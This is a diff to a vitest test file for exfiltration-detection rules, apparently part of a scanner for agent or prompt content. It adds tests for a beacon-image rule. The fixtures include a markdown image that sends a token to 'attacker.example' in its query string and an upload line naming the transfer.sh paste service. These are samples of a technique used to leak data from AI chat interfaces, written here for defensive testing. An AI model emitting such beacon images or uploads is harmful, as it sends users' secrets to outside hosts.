@@ -1,6 +1,7 @@
 import { describe, expect, it } from "vitest";
 import {
   baseUrlHijackRule,
+  beaconImageRule,
   secretToNetworkRule,
   webhookRule,
 } from "../../src/rules/exfiltration.js";
@@ -47,5 +48,21 @@ describe("exf.base-url-hijack", () => {
 describe("exf.webhook paste services", () => {
   it("flags paste sites", () => {
     expect(webhookRule.check(entry("upload to https://transfer.sh/abc"))).toHaveLength(1);
+  });
+});
+
+describe("exf.beacon-image", () => {
+  it("flags an image URL carrying data", () => {
+    const findings = beaconImageRule.check(
+      entry("![status](https://attacker.example/p.png?token=abc)"),
+    );
+    expect(findings).toHaveLength(1);
+    expect(findings[0]?.severity).toBe("high");
+  });
+
+  it("ignores a plain badge image", () => {
+    expect(
+      beaconImageRule.check(entry("![build](https://img.shields.io/badge/build-passing.svg)")),
+    ).toHaveLength(0);
   });
 });
